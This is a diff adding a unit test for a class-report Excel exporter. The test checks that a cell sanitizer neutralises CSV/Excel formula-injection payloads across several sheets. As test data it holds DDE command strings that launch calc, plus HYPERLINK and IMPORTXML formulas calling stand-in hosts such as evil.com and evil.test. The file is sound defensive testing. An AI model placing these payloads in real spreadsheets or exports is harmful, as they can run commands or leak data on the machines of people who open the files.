@@ -10,6 +10,7 @@ import {
   generateClassReportFile,
   reportClassIdSchema,
   reportFormatSchema,
+  sanitizeExcelCellValue,
 } from '@/modules/reports';
 
 function createRealisticVietnameseAnalytics(): ClassProgressAnalytics {
@@ -548,6 +549,52 @@ describe('M9 Reports — Excel Builder (.xlsx)', () => {
       'Tiến độ Flashcard',
       'Phân tích câu hỏi',
     ]);
+  });
+
+  it('neutralizes Excel Formula Injection payloads across all sheets', async () => {
+    expect(sanitizeExcelCellValue('=HYPERLINK("http://evil.com","Click")')).toBe(
+      '\'=HYPERLINK("http://evil.com","Click")'
+    );
+    expect(sanitizeExcelCellValue('+cmd|\' /C calc\'!A0')).toBe(
+      '\'+cmd|\' /C calc\'!A0'
+    );
+    expect(sanitizeExcelCellValue('-2+3')).toBe('\'-2+3');
+    expect(sanitizeExcelCellValue('@SUM(1+1)')).toBe('\'@SUM(1+1)');
+    expect(sanitizeExcelCellValue('\t=1+1')).toBe('\'\t=1+1');
+    expect(sanitizeExcelCellValue('\r=1+1')).toBe('\'\r=1+1');
+    expect(sanitizeExcelCellValue('   =1+1')).toBe('\'   =1+1');
+    expect(sanitizeExcelCellValue('Nguyễn Văn Đạt')).toBe('Nguyễn Văn Đạt');
+    expect(sanitizeExcelCellValue('—')).toBe('—');
+    expect(sanitizeExcelCellValue('')).toBe('');
+
+    const analytics = createRealisticVietnameseAnalytics();
+    analytics.classInfo.name = '=CMD|" /C calc"!A0';
+    analytics.students[0]!.fullName = '+HYPERLINK("https://evil.test")';
+    analytics.students[0]!.studentCode = '@SUM(A1:A9)';
+    analytics.assignments[0]!.title = '-1+1';
+    analytics.itemAnalysis[0]!.promptSnapshot = '\t=IMPORTXML("http://evil.test","//a")';
+    analytics.itemAnalysis[0]!.topWrongFillBlankAnswers[0]!.sampleRawText =
+      '=1+1';
+
+    const buffer = await buildClassReportExcelBuffer(analytics);
+    const loaded = new ExcelJS.Workbook();
+    await loaded.xlsx.load(toArrayBuffer(buffer));
+
+    const overview = loaded.getWorksheet('Tổng quan lớp')!;
+    expect(overview.getRow(4).getCell(2).value).toBe('\'=CMD|" /C calc"!A0');
+
+    const scoreboard = loaded.getWorksheet('Bảng điểm học viên')!;
+    expect(scoreboard.getRow(1).getCell(8).value).toBe('\'-1+1');
+    expect(scoreboard.getRow(2).getCell(2).value).toBe(
+      '\'+HYPERLINK("https://evil.test")'
+    );
+    expect(scoreboard.getRow(2).getCell(3).value).toBe('\'@SUM(A1:A9)');
+
+    const analysis = loaded.getWorksheet('Phân tích câu hỏi')!;
+    expect(analysis.getRow(2).getCell(4).value).toBe(
+      '\'\t=IMPORTXML("http://evil.test","//a")'
+    );
+    expect(String(analysis.getRow(2).getCell(9).value)).toContain('"\'=1+1"');
   });
 });
 
